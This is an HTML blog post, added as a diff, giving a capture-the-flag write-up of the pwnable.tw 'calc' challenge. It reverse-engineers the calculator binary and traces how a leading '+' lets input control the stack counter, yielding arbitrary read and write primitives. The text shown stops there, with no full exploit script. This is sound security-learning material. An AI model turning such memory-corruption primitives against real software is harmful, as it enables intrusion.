@@ -1,0 +1,509 @@
+<!DOCTYPE html><html lang="en" data-theme="dark"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no"><title>pwnable.tw — calc | Just a Blog by Sharkkcode ... 紀錄，也是一種享受生活的方式 XD</title><meta name="keywords" content="CTF,PWN"><meta name="author" content="Sharkkcode"><meta name="copyright" content="Sharkkcode"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#0d0d0d"><meta name="description" content="pwnable.tw — calc Challenge https:&#x2F;&#x2F;pwnable.tw&#x2F;challenge&#x2F;#3 calc [150 pts] Have you ever use Microsoft calculator? nc chall.pwnable.tw 10100 https:&#x2F;&#x2F;pwnable.tw&#x2F;static&#x2F;chall&#x2F;calc Basic observations Run">
+<meta property="og:type" content="article">
+<meta property="og:title" content="pwnable.tw — calc">
+<meta property="og:url" content="https://sharkkcode.github.io/2026/12/11/pwnable-tw-%E2%80%94-calc/index.html">
+<meta property="og:site_name" content="Just a Blog by Sharkkcode ... 紀錄，也是一種享受生活的方式 XD">
+<meta property="og:description" content="pwnable.tw — calc Challenge https:&#x2F;&#x2F;pwnable.tw&#x2F;challenge&#x2F;#3 calc [150 pts] Have you ever use Microsoft calculator? nc chall.pwnable.tw 10100 https:&#x2F;&#x2F;pwnable.tw&#x2F;static&#x2F;chall&#x2F;calc Basic observations Run">
+<meta property="og:locale" content="en_US">
+<meta property="og:image" content="https://sharkkcode.github.io/img/wall.jpg">
+<meta property="article:published_time" content="2026-12-11T03:43:28.000Z">
+<meta property="article:modified_time" content="2026-12-11T03:45:04.741Z">
+<meta property="article:author" content="Sharkkcode">
+<meta property="article:tag" content="CTF">
+<meta property="article:tag" content="PWN">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://sharkkcode.github.io/img/wall.jpg"><link rel="shortcut icon" href="/img/fishingcat.jpg"><link rel="canonical" href="https://sharkkcode.github.io/2026/12/11/pwnable-tw-%E2%80%94-calc/"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free/css/all.min.css" media="print" onload="this.media='all'"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fancyapps/ui/dist/fancybox.min.css" media="print" onload="this.media='all'"><script>const GLOBAL_CONFIG = { 
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  noticeOutdate: undefined,
+  highlight: {"plugin":"highlighjs","highlightCopy":true,"highlightLang":false,"highlightHeightLimit":false},
+  copy: {
+    success: 'Copy successfully',
+    error: 'Copy error',
+    noSupport: 'The browser does not support'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: 'days',
+  date_suffix: {
+    just: 'Just',
+    min: 'minutes ago',
+    hour: 'hours ago',
+    day: 'days ago',
+    month: 'months ago'
+  },
+  copyright: undefined,
+  lightbox: 'fancybox',
+  Snackbar: undefined,
+  source: {
+    justifiedGallery: {
+      js: 'https://cdn.jsdelivr.net/npm/flickr-justified-gallery/dist/fjGallery.min.js',
+      css: 'https://cdn.jsdelivr.net/npm/flickr-justified-gallery/dist/fjGallery.min.css'
+    }
+  },
+  isPhotoFigcaption: false,
+  islazyload: false,
+  isAnchor: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'pwnable.tw — calc',
+  isPost: true,
+  isHome: false,
+  isHighlightShrink: false,
+  isToc: true,
+  postUpdate: '2026-12-11 11:45:04'
+}</script><noscript><style type="text/css">
+  #nav {
+    opacity: 1
+  }
+  .justified-gallery img {
+    opacity: 1
+  }
+
+  #recent-posts time,
+  #post-meta time {
+    display: inline !important
+  }
+</style></noscript><script>(win=>{
+    win.saveToLocal = {
+      set: function setWithExpiry(key, value, ttl) {
+        if (ttl === 0) return
+        const now = new Date()
+        const expiryDay = ttl * 86400000
+        const item = {
+          value: value,
+          expiry: now.getTime() + expiryDay,
+        }
+        localStorage.setItem(key, JSON.stringify(item))
+      },
+
+      get: function getWithExpiry(key) {
+        const itemStr = localStorage.getItem(key)
+
+        if (!itemStr) {
+          return undefined
+        }
+        const item = JSON.parse(itemStr)
+        const now = new Date()
+
+        if (now.getTime() > item.expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return item.value
+      }
+    }
+  
+    win.getScript = url => new Promise((resolve, reject) => {
+      const script = document.createElement('script')
+      script.src = url
+      script.async = true
+      script.onerror = reject
+      script.onload = script.onreadystatechange = function() {
+        const loadState = this.readyState
+        if (loadState && loadState !== 'loaded' && loadState !== 'complete') return
+        script.onload = script.onreadystatechange = null
+        resolve()
+      }
+      document.head.appendChild(script)
+    })
+  
+      win.activateDarkMode = function () {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      win.activateLightMode = function () {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+      const t = saveToLocal.get('theme')
+    
+          if (t === 'dark') activateDarkMode()
+          else if (t === 'light') activateLightMode()
+        
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        if (asideStatus === 'hide') {
+          document.documentElement.classList.add('hide-aside')
+        } else {
+          document.documentElement.classList.remove('hide-aside')
+        }
+      }
+    
+    const detectApple = () => {
+      if(/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)){
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+    })(window)</script><script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-2445008510937449" crossorigin="anonymous"></script><link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Source+Serif+4:wght@400;600;700&family=Noto+Sans+TC:wght@400;500;700&family=JetBrains+Mono:wght@400;700&display=swap"><link rel="stylesheet" href="/css/custom.css"><meta name="generator" content="Hexo 6.2.0"></head><body><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img is-center"><img src="/img/fishingcat.jpg" onerror="onerror=null;src='/img/friend_404.gif'" alt="avatar"/></div><div class="sidebar-site-data site-data is-center"><a href="/archives/"><div class="headline">Articles</div><div class="length-num">50</div></a><a href="/tags/"><div class="headline">Tags</div><div class="length-num">20</div></a><a href="/categories/"><div class="headline">Categories</div><div class="length-num">5</div></a></div><hr/><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><span> Home</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><span> Archives</span></a></div><div class="menus_item"><a class="site-page" href="https://sharkkcode.github.io/2022/07/08/About-Sharkkcode/"><span> About</span></a></div><div class="menus_item"><a class="site-page" href="https://sharkkcode.github.io/2022/09/14/Portfolio/"><span> Portfolio</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><span> Tags</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><span> Categories</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url('/img/wall.jpg')"><nav id="nav"><span id="blog_name"><a id="site-name" href="/">Just a Blog by Sharkkcode ... 紀錄，也是一種享受生活的方式 XD</a></span><div id="menus"><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><span> Home</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><span> Archives</span></a></div><div class="menus_item"><a class="site-page" href="https://sharkkcode.github.io/2022/07/08/About-Sharkkcode/"><span> About</span></a></div><div class="menus_item"><a class="site-page" href="https://sharkkcode.github.io/2022/09/14/Portfolio/"><span> Portfolio</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><span> Tags</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><span> Categories</span></a></div></div><div id="toggle-menu"><a class="site-page"><i class="fas fa-bars fa-fw"></i></a></div></div></nav><div id="post-info"><h1 class="post-title">pwnable.tw — calc</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">Created</span><time class="post-meta-date-created" datetime="2026-12-11T03:43:28.000Z" title="Created 2026-12-11 11:43:28">2026-12-11</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">Updated</span><time class="post-meta-date-updated" datetime="2026-12-11T03:45:04.741Z" title="Updated 2026-12-11 11:45:04">2026-12-11</time></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title="pwnable.tw — calc"><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">Post View:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="post-content" id="article-container"><h1 id="pwnable.tw-calc">pwnable.tw — calc</h1>
+<h2 id="challenge">Challenge</h2>
+<p>https://pwnable.tw/challenge/#3<br />
+calc [150 pts]<br />
+Have you ever use Microsoft calculator?<br />
+<code>nc chall.pwnable.tw 10100</code><br />
+https://pwnable.tw/static/chall/calc</p>
+<h3 id="basic-observations">Basic observations</h3>
+<p>Running <code>file</code> and <code>pwn checksec</code>, I can see the binary is a 32-bit i386 ELF, statically linked and not stripped. It's compiled without PIE, and has NX, a stack canary and Partial RELRO.</p>
+<p>When I run it, it prints <code>=== Welcome to SECPROG calculator ===</code> and evaluates 1 expression per line: <code>1+1</code> gives <code>2</code>, <code>3+4*2</code> gives <code>11</code>, <code>2*3+4</code> gives <code>10</code>, <code>10-3-2</code> gives <code>5</code> and <code>20/6</code> gives <code>3</code>. <code>7%3</code> gives <code>7</code>, <code>0</code> prints <code>prevent division by zero</code>, and <code>1++1</code> prints <code>expression error!</code>.</p>
+<h2 id="reverse-engineering">Reverse engineering</h2>
+<h3 id="main"><code>main</code></h3>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="type">void</span> <span class="title function_">main</span><span class="params">(<span class="type">void</span>)</span> &#123;</span><br><span class="line">    signal(SIGALRM, timeout);</span><br><span class="line">    alarm(<span class="number">60</span>);</span><br><span class="line">    <span class="built_in">puts</span>(<span class="string">&quot;=== Welcome to SECPROG calculator ===&quot;</span>);</span><br><span class="line">    fflush(<span class="built_in">stdout</span>);</span><br><span class="line">    calc();</span><br><span class="line">    <span class="built_in">puts</span>(<span class="string">&quot;Merry Christmas!&quot;</span>);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>All the logic is in <code>calc</code>.</p>
+<h3 id="calc"><code>calc</code></h3>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="type">void</span> <span class="title function_">calc</span><span class="params">(<span class="type">void</span>)</span> &#123;</span><br><span class="line">    <span class="type">int</span>  pool[<span class="number">101</span>];</span><br><span class="line">    <span class="type">char</span> buf[<span class="number">1024</span>];</span><br><span class="line">    <span class="keyword">while</span> (<span class="number">1</span>) &#123;</span><br><span class="line">        bzero(buf, <span class="number">1024</span>);</span><br><span class="line">        <span class="keyword">if</span> (get_expr(buf, <span class="number">1024</span>) == <span class="number">0</span>)</span><br><span class="line">            <span class="keyword">break</span>;</span><br><span class="line">        init_pool(pool);</span><br><span class="line">        <span class="keyword">if</span> (parse_expr(buf, pool) != <span class="number">0</span>) &#123;</span><br><span class="line">            <span class="built_in">printf</span>(<span class="string">&quot;%d\n&quot;</span>, pool[pool[<span class="number">0</span>]]);</span><br><span class="line">            fflush(<span class="built_in">stdout</span>);</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>calc</code> keeps reading an expression and parsing it until <code>get_expr</code> returns 0.</p>
+<h3 id="get_expr"><code>get_expr</code></h3>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="type">int</span> <span class="title function_">get_expr</span><span class="params">(<span class="type">char</span> *buf, <span class="type">int</span> size)</span> &#123;</span><br><span class="line">    <span class="type">char</span> c;</span><br><span class="line">    <span class="type">int</span>  len = <span class="number">0</span>;</span><br><span class="line">    <span class="keyword">while</span> (len &lt; size) &#123;</span><br><span class="line">        <span class="keyword">if</span> (read(<span class="number">0</span>, &amp;c, <span class="number">1</span>) == <span class="number">-1</span> || c == <span class="string">&#x27;\n&#x27;</span>)</span><br><span class="line">            <span class="keyword">break</span>;</span><br><span class="line">        <span class="keyword">if</span> (c == <span class="string">&#x27;+&#x27;</span> || c == <span class="string">&#x27;-&#x27;</span> || c == <span class="string">&#x27;*&#x27;</span> || c == <span class="string">&#x27;/&#x27;</span> || c == <span class="string">&#x27;%&#x27;</span></span><br><span class="line">            || (c &gt;= <span class="string">&#x27;0&#x27;</span> &amp;&amp; c &lt;= <span class="string">&#x27;9&#x27;</span>)) &#123;</span><br><span class="line">            buf[len++] = c;</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;</span><br><span class="line">    buf[len] = <span class="string">&#x27;\0&#x27;</span>;</span><br><span class="line">    <span class="keyword">return</span> len;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>get_expr</code> keeps only digits and <code>+ - * / %</code>, and drops every other character.</p>
+<h3 id="init_pool"><code>init_pool</code></h3>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="type">void</span> <span class="title function_">init_pool</span><span class="params">(<span class="type">int</span> *pool)</span> &#123;</span><br><span class="line">    pool[<span class="number">0</span>] = <span class="number">0</span>;</span><br><span class="line">    <span class="keyword">for</span> (<span class="type">int</span> i = <span class="number">0</span>; i &lt; <span class="number">100</span>; i++)</span><br><span class="line">        pool[i + <span class="number">1</span>] = <span class="number">0</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>init_pool</code> sets every element of <code>pool</code> to 0.</p>
+<h3 id="parse_expr"><code>parse_expr</code></h3>
+<p>In <code>parse_expr</code>, the parts that matter are where numbers are pushed onto <code>pool</code> and how operators are handled:</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="type">int</span> <span class="title function_">parse_expr</span><span class="params">(<span class="type">char</span> *expr, <span class="type">int</span> *pool)</span> &#123;</span><br><span class="line">    <span class="type">char</span>  op[<span class="number">100</span>];</span><br><span class="line">    <span class="type">int</span>   top = <span class="number">0</span>;</span><br><span class="line">    <span class="type">char</span> *tok_start = expr;</span><br><span class="line">    bzero(op, <span class="number">100</span>);</span><br><span class="line">    <span class="keyword">for</span> (<span class="type">int</span> i = <span class="number">0</span>; ; i++) &#123;</span><br><span class="line">        <span class="keyword">if</span> (expr[i] &gt;= <span class="string">&#x27;0&#x27;</span> &amp;&amp; expr[i] &lt;= <span class="string">&#x27;9&#x27;</span>)</span><br><span class="line">            <span class="keyword">continue</span>;</span><br><span class="line">        <span class="comment">// ...</span></span><br><span class="line">        <span class="type">int</span> num = atoi(numstr);</span><br><span class="line">        <span class="keyword">if</span> (num &gt; <span class="number">0</span>) &#123;</span><br><span class="line">            <span class="type">int</span> old_count = pool[<span class="number">0</span>];</span><br><span class="line">            pool[<span class="number">0</span>] = old_count + <span class="number">1</span>;</span><br><span class="line">            pool[old_count + <span class="number">1</span>] = num;</span><br><span class="line">        &#125;</span><br><span class="line">        <span class="keyword">if</span> (expr[i] != <span class="string">&#x27;\0&#x27;</span> &amp;&amp; !(expr[i + <span class="number">1</span>] &gt;= <span class="string">&#x27;0&#x27;</span> &amp;&amp; expr[i + <span class="number">1</span>] &lt;= <span class="string">&#x27;9&#x27;</span>)) &#123;</span><br><span class="line">            <span class="built_in">puts</span>(<span class="string">&quot;expression error!&quot;</span>);</span><br><span class="line">            fflush(<span class="built_in">stdout</span>);</span><br><span class="line">            <span class="keyword">return</span> <span class="number">0</span>;</span><br><span class="line">        &#125;</span><br><span class="line">        tok_start = expr + i + <span class="number">1</span>;</span><br><span class="line">        <span class="keyword">if</span> (op[top] == <span class="string">&#x27;\0&#x27;</span>) &#123;</span><br><span class="line">            op[top] = expr[i];</span><br><span class="line">        &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">            <span class="keyword">switch</span> (expr[i]) &#123;</span><br><span class="line">            <span class="keyword">case</span> <span class="string">&#x27;%&#x27;</span>: <span class="keyword">case</span> <span class="string">&#x27;*&#x27;</span>: <span class="keyword">case</span> <span class="string">&#x27;/&#x27;</span>:</span><br><span class="line">                <span class="keyword">if</span> (op[top] == <span class="string">&#x27;+&#x27;</span> || op[top] == <span class="string">&#x27;-&#x27;</span>) &#123;</span><br><span class="line">                    op[top + <span class="number">1</span>] = expr[i];</span><br><span class="line">                    top++;</span><br><span class="line">                &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">                    eval(pool, op[top]);</span><br><span class="line">                    op[top] = expr[i];</span><br><span class="line">                &#125;</span><br><span class="line">                <span class="keyword">break</span>;</span><br><span class="line">            <span class="keyword">case</span> <span class="string">&#x27;+&#x27;</span>: <span class="keyword">case</span> <span class="string">&#x27;-&#x27;</span>:</span><br><span class="line">                eval(pool, op[top]);</span><br><span class="line">                op[top] = expr[i];</span><br><span class="line">                <span class="keyword">break</span>;</span><br><span class="line">            <span class="keyword">default</span>:</span><br><span class="line">                eval(pool, op[top]);</span><br><span class="line">                top--;</span><br><span class="line">                <span class="keyword">break</span>;</span><br><span class="line">            &#125;</span><br><span class="line">        &#125;</span><br><span class="line">        <span class="keyword">if</span> (expr[i] == <span class="string">&#x27;\0&#x27;</span>) &#123;</span><br><span class="line">            <span class="keyword">for</span> (; top &gt;= <span class="number">0</span>; top--)</span><br><span class="line">                eval(pool, op[top]);</span><br><span class="line">            <span class="keyword">return</span> <span class="number">1</span>;</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>pool</code> is a number stack: <code>pool[0]</code> is the number of operands and also the index of the top, and each positive number is pushed above it. <code>op</code> is the operator stack: <code>*</code>, <code>/</code> and <code>%</code> are stacked on top of a pending <code>+</code> or <code>-</code>. An operator must be followed by a digit, which is why <code>1++1</code> fails, but nothing checks what comes before it.</p>
+<p>Here's how <code>pool</code> and <code>op</code> change while parsing <code>12+34*2-5</code>. <code>p0</code> is <code>pool[0]</code>, <code>p1</code> to <code>p3</code> are the operands in <code>pool[1..]</code>, and <code>op</code> is the operator stack:</p>
+<table>
+<thead>
+<tr class="header">
+<th style="text-align: center;">Token</th>
+<th style="text-align: center;">p0</th>
+<th style="text-align: center;">p1</th>
+<th style="text-align: center;">p2</th>
+<th style="text-align: center;">p3</th>
+<th style="text-align: center;">op</th>
+<th style="text-align: left;">Note</th>
+</tr>
+</thead>
+<tbody>
+<tr class="odd">
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>0</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: left;">start</td>
+</tr>
+<tr class="even">
+<td style="text-align: center;"><code>12</code></td>
+<td style="text-align: center;"><code>1</code></td>
+<td style="text-align: center;"><code>12</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: left;">push 12</td>
+</tr>
+<tr class="odd">
+<td style="text-align: center;"><code>+</code></td>
+<td style="text-align: center;"><code>1</code></td>
+<td style="text-align: center;"><code>12</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>+</code></td>
+<td style="text-align: left;">store <code>+</code></td>
+</tr>
+<tr class="even">
+<td style="text-align: center;"><code>34</code></td>
+<td style="text-align: center;"><code>2</code></td>
+<td style="text-align: center;"><code>12</code></td>
+<td style="text-align: center;"><code>34</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>+</code></td>
+<td style="text-align: left;">push 34</td>
+</tr>
+<tr class="odd">
+<td style="text-align: center;"><code>*</code></td>
+<td style="text-align: center;"><code>2</code></td>
+<td style="text-align: center;"><code>12</code></td>
+<td style="text-align: center;"><code>34</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>+ *</code></td>
+<td style="text-align: left;"><code>*</code> binds tighter than <code>+</code>, stack it</td>
+</tr>
+<tr class="even">
+<td style="text-align: center;"><code>2</code></td>
+<td style="text-align: center;"><code>3</code></td>
+<td style="text-align: center;"><code>12</code></td>
+<td style="text-align: center;"><code>34</code></td>
+<td style="text-align: center;"><code>2</code></td>
+<td style="text-align: center;"><code>+ *</code></td>
+<td style="text-align: left;">push 2</td>
+</tr>
+<tr class="odd">
+<td style="text-align: center;"><code>-</code></td>
+<td style="text-align: center;"><code>2</code></td>
+<td style="text-align: center;"><code>12</code></td>
+<td style="text-align: center;"><code>68</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>+ -</code></td>
+<td style="text-align: left;">eval <code>*</code>: 34×2=68, pop: p0 3→2</td>
+</tr>
+<tr class="even">
+<td style="text-align: center;"><code>5</code></td>
+<td style="text-align: center;"><code>3</code></td>
+<td style="text-align: center;"><code>12</code></td>
+<td style="text-align: center;"><code>68</code></td>
+<td style="text-align: center;"><code>5</code></td>
+<td style="text-align: center;"><code>+ -</code></td>
+<td style="text-align: left;">push 5</td>
+</tr>
+<tr class="odd">
+<td style="text-align: center;"><code>\0</code></td>
+<td style="text-align: center;"><code>2</code></td>
+<td style="text-align: center;"><code>12</code></td>
+<td style="text-align: center;"><code>63</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>+</code></td>
+<td style="text-align: left;">eval <code>-</code>: 68−5=63, pop: p0 3→2</td>
+</tr>
+<tr class="even">
+<td style="text-align: center;"><code>\0</code></td>
+<td style="text-align: center;"><code>1</code></td>
+<td style="text-align: center;"><code>75</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: left;">flush <code>+</code>: 12+63=75, pop: p0 2→1</td>
+</tr>
+<tr class="odd">
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>1</code></td>
+<td style="text-align: center;"><code>75</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: left;">print 75</td>
+</tr>
+</tbody>
+</table>
+<h3 id="eval"><code>eval</code></h3>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="type">void</span> <span class="title function_">eval</span><span class="params">(<span class="type">int</span> *pool, <span class="type">char</span> op)</span> &#123;</span><br><span class="line">    <span class="keyword">if</span> (op == <span class="string">&#x27;+&#x27;</span>)</span><br><span class="line">        pool[pool[<span class="number">0</span>] - <span class="number">1</span>] = pool[pool[<span class="number">0</span>] - <span class="number">1</span>] + pool[pool[<span class="number">0</span>]];</span><br><span class="line">    <span class="keyword">else</span> <span class="keyword">if</span> (op == <span class="string">&#x27;*&#x27;</span>)</span><br><span class="line">        pool[pool[<span class="number">0</span>] - <span class="number">1</span>] = pool[pool[<span class="number">0</span>] - <span class="number">1</span>] * pool[pool[<span class="number">0</span>]];</span><br><span class="line">    <span class="keyword">else</span> <span class="keyword">if</span> (op == <span class="string">&#x27;-&#x27;</span>)</span><br><span class="line">        pool[pool[<span class="number">0</span>] - <span class="number">1</span>] = pool[pool[<span class="number">0</span>] - <span class="number">1</span>] - pool[pool[<span class="number">0</span>]];</span><br><span class="line">    <span class="keyword">else</span> <span class="keyword">if</span> (op == <span class="string">&#x27;/&#x27;</span>)</span><br><span class="line">        pool[pool[<span class="number">0</span>] - <span class="number">1</span>] = pool[pool[<span class="number">0</span>] - <span class="number">1</span>] / pool[pool[<span class="number">0</span>]];</span><br><span class="line">    pool[<span class="number">0</span>] = pool[<span class="number">0</span>] - <span class="number">1</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>eval</code> applies <code>op</code> to the top 2 operands, stores the result in the lower one, <code>pool[pool[0] - 1]</code>, and pops the top by decrementing <code>pool[0]</code>. It has no case for <code>%</code>, which is why <code>7%3</code> printed <code>7</code>.</p>
+<p>Looking at <code>parse_expr</code> and <code>eval</code> together, if I enter <code>+m</code> (<code>m</code> being any reasonable integer), the leading <code>+</code> has no left operand. Once <code>m</code> is pushed, <code>pool[pool[0] - 1]</code> is <code>pool[0]</code> itself, so <code>eval</code> adds <code>m</code> to the operand count, and after the decrement <code>pool[0]</code> is exactly <code>m</code>. <code>calc</code> prints <code>pool[pool[0]]</code>, so with <code>pool[0]</code> under my control, I already have an arbitrary read.</p>
+<table>
+<thead>
+<tr class="header">
+<th style="text-align: center;">Token</th>
+<th style="text-align: center;">p0</th>
+<th style="text-align: center;">p1</th>
+<th style="text-align: center;">p[m]</th>
+<th style="text-align: center;">p[m+1]</th>
+<th style="text-align: center;">op</th>
+<th style="text-align: left;">Note</th>
+</tr>
+</thead>
+<tbody>
+<tr class="odd">
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>0</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: left;">start</td>
+</tr>
+<tr class="even">
+<td style="text-align: center;"><code>+</code></td>
+<td style="text-align: center;"><code>0</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>+</code></td>
+<td style="text-align: left;">store <code>+</code></td>
+</tr>
+<tr class="odd">
+<td style="text-align: center;"><code>m</code></td>
+<td style="text-align: center;"><code>1</code></td>
+<td style="text-align: center;"><code>m</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>+</code></td>
+<td style="text-align: left;">push m</td>
+</tr>
+<tr class="even">
+<td style="text-align: center;"><code>\0</code></td>
+<td style="text-align: center;"><code>m</code></td>
+<td style="text-align: center;"><code>m</code></td>
+<td style="text-align: center;"><code>pool[m]</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: left;">eval <code>+</code>: p0=1+m, pop: p0 1+m→m</td>
+</tr>
+<tr class="odd">
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>m</code></td>
+<td style="text-align: center;"><code>m</code></td>
+<td style="text-align: center;"><code>pool[m]</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: left;">print <code>pool[m]</code></td>
+</tr>
+</tbody>
+</table>
+<p><code>+m+n</code> goes 1 step further. The second <code>+</code> sets <code>pool[0]</code> to <code>m</code> the same way, <code>n</code> is pushed into <code>pool[m+1]</code>, and the final <code>eval</code> adds it to <code>pool[m]</code>. Since the read tells me what <code>pool[m]</code> holds, I can set it to any value, which gives me an arbitrary write as well 😈</p>
+<table>
+<thead>
+<tr class="header">
+<th style="text-align: center;">Token</th>
+<th style="text-align: center;">p0</th>
+<th style="text-align: center;">p1</th>
+<th style="text-align: center;">p[m]</th>
+<th style="text-align: center;">p[m+1]</th>
+<th style="text-align: center;">op</th>
+<th style="text-align: left;">Note</th>
+</tr>
+</thead>
+<tbody>
+<tr class="odd">
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>0</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: left;">start</td>
+</tr>
+<tr class="even">
+<td style="text-align: center;"><code>+</code></td>
+<td style="text-align: center;"><code>0</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>+</code></td>
+<td style="text-align: left;">store <code>+</code></td>
+</tr>
+<tr class="odd">
+<td style="text-align: center;"><code>m</code></td>
+<td style="text-align: center;"><code>1</code></td>
+<td style="text-align: center;"><code>m</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>+</code></td>
+<td style="text-align: left;">push m</td>
+</tr>
+<tr class="even">
+<td style="text-align: center;"><code>+</code></td>
+<td style="text-align: center;"><code>m</code></td>
+<td style="text-align: center;"><code>m</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>+</code></td>
+<td style="text-align: left;">eval <code>+</code>: p0=1+m, pop: p0 1+m→m, store <code>+</code></td>
+</tr>
+<tr class="odd">
+<td style="text-align: center;"><code>n</code></td>
+<td style="text-align: center;"><code>m+1</code></td>
+<td style="text-align: center;"><code>m</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>n</code></td>
+<td style="text-align: center;"><code>+</code></td>
+<td style="text-align: left;">push n</td>
+</tr>
+<tr class="even">
+<td style="text-align: center;"><code>\0</code></td>
+<td style="text-align: center;"><code>m</code></td>
+<td style="text-align: center;"><code>m</code></td>
+<td style="text-align: center;"><code>pool[m]+n</code></td>
+<td style="text-align: center;"><code>n</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: left;">eval <code>+</code>: pool[m]+n, pop: p0 m+1→m</td>
+</tr>
+<tr class="odd">
+<td style="text-align: center;"></td>
+<td style="text-align: center;"><code>m</code></td>
+<td style="text-align: center;"><code>m</code></td>
+<td style="text-align: center;"><code>pool[m]+n</code></td>
+<td style="text-align: center;"><code>n</code></td>
+<td style="text-align: center;"></td>
+<td style="text-align: left;">print <code>pool[m]+n</code></td>
+</tr>
